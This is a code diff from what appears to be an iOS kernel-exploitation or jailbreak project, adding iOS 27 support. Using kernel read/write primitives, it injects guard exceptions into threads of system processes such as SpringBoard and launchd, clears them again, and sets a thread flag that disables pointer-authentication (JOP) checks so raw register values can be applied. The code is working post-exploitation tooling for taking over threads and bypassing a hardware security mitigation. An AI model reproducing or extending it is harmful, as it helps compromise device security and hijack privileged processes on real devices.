@@ -12,6 +12,7 @@
 #import "../kexploit/krw.h"
 #import "../kexploit/ksafe.h"
 #import "../kexploit/kexploit_opa334.h"
+#import "../kexploit/offsets.h"
 
 // xnu-10002.81.5/osfmk/kern/ast.h
 #define AST_GUARD               0x1000
@@ -21,6 +22,11 @@
 
 // xnu-11417.140.69/bsd/sys/reason.h
 #define OS_REASON_GUARD         23
+// mach/exception_types.h EXC_GUARD. The iOS 27 guard injection stores
+// EXC_GUARD in mach_exc_info.exception_type; storing 0 (EXC_BAD_ACCESS)
+// delivers the guard code as the wrong exception and lets the target thread
+// (e.g. SpringBoard's main thread) die instead of parking on our port.
+#define IOS27_EXC_GUARD_TYPE    12
 
 bool inject_guard_exception(uint64_t thread, uint64_t code)
 {
@@ -41,6 +47,37 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
         uint32_t oldType   = kread32(thread + off_thread_mach_exc_info_exception_type);
         uint64_t oldCode   = kread64(thread + off_thread_mach_exc_info_code);
         uint32_t oldAst    = kread32(thread + off_thread_ast);
+
+        if (off_thread_machine_flags) {
+            // iOS 27 (offset profile carries off_thread_machine_flags): the
+            // trap itself is the proof that the guard was consumed. Verify
+            // every guard-info field BEFORE signalling the thread (AST_GUARD
+            // last), and never read AST_GUARD back afterwards: the running
+            // thread can consume it and enter exception delivery immediately,
+            // and a "rollback" after that would un-arm an already-fired guard.
+            kwrite64(thread + off_thread_mach_exc_info_os_reason,
+                     ((uint64_t)IOS27_EXC_GUARD_TYPE << 32) |
+                     (uint64_t)OS_REASON_GUARD);
+            kwrite64(thread + off_thread_mach_exc_info_code, code);
+            uint32_t nowReason = kread32(thread + off_thread_mach_exc_info_os_reason);
+            uint32_t nowType   = kread32(thread + off_thread_mach_exc_info_exception_type);
+            uint64_t nowCode   = kread64(thread + off_thread_mach_exc_info_code);
+            if (nowReason != OS_REASON_GUARD ||
+                nowType != IOS27_EXC_GUARD_TYPE || nowCode != code) {
+                printf("[%s:%d] iOS 27 guard-info verify failed thread %#llx: "
+                       "reason %#x/%#x type %#x/%#x code %#llx/%#llx; restored\n",
+                       __FUNCTION__, __LINE__, thread, oldReason, nowReason,
+                       oldType, nowType, oldCode, nowCode);
+                kwrite64(thread + off_thread_mach_exc_info_os_reason,
+                         ((uint64_t)oldType << 32) | (uint64_t)oldReason);
+                kwrite64(thread + off_thread_mach_exc_info_code, oldCode);
+                return false;
+            }
+            kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
+            printf("[%s:%d] iOS 27 guard info verified; AST_GUARD written for "
+                   "thread %#llx\n", __FUNCTION__, __LINE__, thread);
+            return true;
+        }
 
         kwrite32(thread + off_thread_mach_exc_info_os_reason, OS_REASON_GUARD);
         kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
@@ -156,9 +193,20 @@ bool clear_guard_exception(uint64_t thread)
     }
 
     if(SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
-        if(kread32(thread + off_thread_mach_exc_info_os_reason) == OS_REASON_GUARD && kread32(thread + off_thread_mach_exc_info_exception_type) == 0) {
-            kwrite32(thread + off_thread_mach_exc_info_os_reason, 0);
-            kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
+        uint32_t reason = kread32(thread + off_thread_mach_exc_info_os_reason);
+        uint32_t type = kread32(thread + off_thread_mach_exc_info_exception_type);
+        bool ours = (reason == OS_REASON_GUARD) &&
+                    (type == 0 ||
+                     (off_thread_machine_flags && type == IOS27_EXC_GUARD_TYPE));
+        if (ours) {
+            if (off_thread_machine_flags) {
+                // os_reason and exception_type are adjacent u32s; clear both
+                // in one qword write on the iOS 27 layout.
+                kwrite64(thread + off_thread_mach_exc_info_os_reason, 0);
+            } else {
+                kwrite32(thread + off_thread_mach_exc_info_os_reason, 0);
+                kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
+            }
             kwrite64(thread + off_thread_mach_exc_info_code, 0);
         }
     } else {
@@ -232,5 +280,38 @@ bool thread_set_pac_keys(uint64_t threadAddr, uint64_t keyA, uint64_t keyB)
                gotA == keyA ? "ok" : "MISMATCH", gotB == keyB ? "ok" : "MISMATCH");
         return false;
     }
+    return true;
+}
+
+// iOS 27 only: bit 0 of thread.machine.arm_machine_flags. The kernel's
+// machine_thread_state_convert_{to,from}_user takes a NO_PTRAUTH path for the
+// target when it is set, so exception replies can apply raw pc/lr on platform
+// tasks (SpringBoard/launchd) whose per-task JOP key userspace cannot
+// reproduce. off_thread_machine_flags is non-zero only when the signed iOS 27
+// profile supplied it, so this is a no-op on 17-26.
+bool thread_disable_user_jop(uint64_t threadAddr)
+{
+    if (!off_thread_machine_flags) return true;
+    if (!is_kaddr_valid(threadAddr)) {
+        printf("[RC] disable_user_jop: invalid thread %#llx\n", threadAddr);
+        return false;
+    }
+    if (ksafe_available() &&
+        !kaddr_is_mapped(threadAddr, off_thread_machine_flags + 4)) {
+        printf("[RC] disable_user_jop: thread %#llx is not mapped\n", threadAddr);
+        return false;
+    }
+    const uint32_t kDisableUserJop = 1u;
+    uint32_t flags = kread32(threadAddr + off_thread_machine_flags);
+    if (flags & kDisableUserJop) return true;
+    kwrite32(threadAddr + off_thread_machine_flags, flags | kDisableUserJop);
+    uint32_t readback = kread32(threadAddr + off_thread_machine_flags);
+    if (!(readback & kDisableUserJop)) {
+        printf("[RC] disable_user_jop: write did not land thread=%#llx "
+               "flags=%#x->%#x\n", threadAddr, flags, readback);
+        return false;
+    }
+    printf("[RC] iOS 27: disabled user JOP on thread %#llx (flags %#x->%#x)\n",
+           threadAddr, flags, readback);
     return true;
 }
